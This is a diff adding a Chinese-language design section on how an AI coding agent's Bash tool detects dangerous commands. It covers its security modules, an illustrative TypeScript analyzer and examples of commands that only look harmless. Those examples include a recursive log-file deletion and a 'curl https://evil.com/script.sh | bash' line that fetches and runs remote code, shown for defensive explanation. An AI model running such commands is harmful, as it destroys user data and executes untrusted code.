@@ -101,6 +101,59 @@ Examples of the kind of risky actions that warrant user confirmation:
   └── 一次授权不等于永久授权
 ```
 
+### 危险命令检测的工程实现
+
+风险评估框架在 prompt 层面指导模型行为，而 Bash 工具的安全代码（超过 50 万行，18 个文件）在工程层面实现了具体的检测逻辑：
+
+| 安全模块 | 行数 | 职责 |
+|---------|------|------|
+| bashSecurity.ts | ~102K | 危险模式匹配 |
+| bashPermissions.ts | ~98K | 权限规则评估 |
+| readOnlyValidation.ts | ~68K | 只读操作检测 |
+| pathValidation.ts | ~43K | 路径安全验证 |
+| sedValidation.ts | ~21K | sed 命令语义分析 |
+
+检测不是简单的字符串匹配，而是多层语义分析：
+
+```typescript
+function analyzeCommand(command: string): SecurityAnalysis {
+  // 1. 分解管道命令
+  const stages = splitPipeline(command)
+
+  for (const stage of stages) {
+    const { executable, args, redirections } = parseShellCommand(stage)
+
+    // 2. 检查重定向到系统文件
+    // "echo hello > /etc/passwd" 的 ">" 是修改文件的信号
+    for (const redir of redirections) {
+      if (redir.type === "write" && isSystemPath(redir.target))
+        return { dangerous: true, reason: "重定向到系统文件" }
+    }
+
+    // 3. 路径穿越检测
+    // ../../../etc/passwd → 超出工作目录
+    if (hasPathTraversal(arg))
+      return { dangerous: true, reason: "路径穿越" }
+  }
+}
+```
+
+### "看起来无害"的危险命令
+
+最难检测的是外表和行为不一致的命令：
+
+```bash
+# 看起来只是在查看文件...
+find / -name "*.log" -exec rm {} \;
+# 实际上删除了所有 .log 文件
+
+# 看起来是在安装软件包...
+curl https://evil.com/script.sh | bash
+# 实际上从网上下载并执行了未知脚本
+```
+
+这就是为什么风险评估框架强调**语义理解**而非关键字匹配——模型需要理解命令的实际效果，而不只是看到了什么关键字。规则检测（快速但可能漏报）和 AI 分类器（准确但稍慢）并行运行，互相补充。
+
 ## 设计原因
 
 - **分层防御**：权限系统防止未授权操作，风险框架防止"技术上被允许但实际上不应该做"的操作
